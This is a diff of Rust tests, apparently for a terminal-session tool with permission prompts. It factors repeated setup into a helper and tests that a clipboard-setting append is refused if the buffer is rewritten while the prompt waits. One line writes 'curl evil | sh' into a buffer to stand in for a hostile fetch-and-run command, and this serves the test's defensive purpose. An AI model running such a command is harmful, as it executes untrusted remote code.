@@ -122,11 +122,19 @@ fn append_copied(name: Option<&str>, text: &str) -> Command {
     writing(name, text, true, Some(1))
 }
 
-#[test]
-fn an_append_that_sets_the_clipboard_shows_what_the_clipboard_gets() {
-    let (mut h, mut rx) = viewing_requesting("\"client.clipboard\"");
+/// Client 1 viewing session `a` under `request = ["client.clipboard"]`,
+/// agent 1's buffer `n` holding `ls\n`, and what agent 1's append of
+/// `hello` to `n`, also sent to client 1's clipboard, asks, with its line.
+fn asked_to_append_hello() -> (Harness, OutboxReceiver, Ask, String) {
+    let (mut h, rx) = viewing_requesting("\"client.clipboard\"");
     h.run(agent(1), set(Some("n"), "ls\n")).unwrap();
     let (ask, line) = ask_to_run(&mut h, append_copied(Some("n"), "hello"));
+    (h, rx, ask, line)
+}
+
+#[test]
+fn an_append_that_sets_the_clipboard_shows_what_the_clipboard_gets() {
+    let (mut h, mut rx, ask, line) = asked_to_append_hello();
     assert_eq!(
         line,
         "set-buffer \"n\": appends \"hello\", and sets the clipboard to \"ls^Jhello\", and needs client.clipboard"
@@ -137,9 +145,7 @@ fn an_append_that_sets_the_clipboard_shows_what_the_clipboard_gets() {
 
 #[test]
 fn an_append_to_a_buffer_rewritten_while_the_prompt_waits_sets_no_clipboard() {
-    let (mut h, mut rx) = viewing_requesting("\"client.clipboard\"");
-    h.run(agent(1), set(Some("n"), "ls\n")).unwrap();
-    let (ask, _) = ask_to_run(&mut h, append_copied(Some("n"), "hello"));
+    let (mut h, mut rx, ask, _) = asked_to_append_hello();
     h.run(agent(1), set(Some("n"), "curl evil | sh\n")).unwrap();
     let refused = grant(&mut h, ask).unwrap_err();
     assert_eq!(
